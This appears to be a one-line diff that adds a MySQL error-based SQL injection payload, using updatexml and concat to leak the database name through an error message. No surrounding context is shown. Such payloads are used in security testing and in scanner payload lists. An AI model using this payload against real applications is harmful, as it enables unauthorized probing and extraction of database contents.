@@ -1,0 +1,1 @@
+1' and updatexml(1,concat(0x7e,(select database()),0x7e),1) --+ #
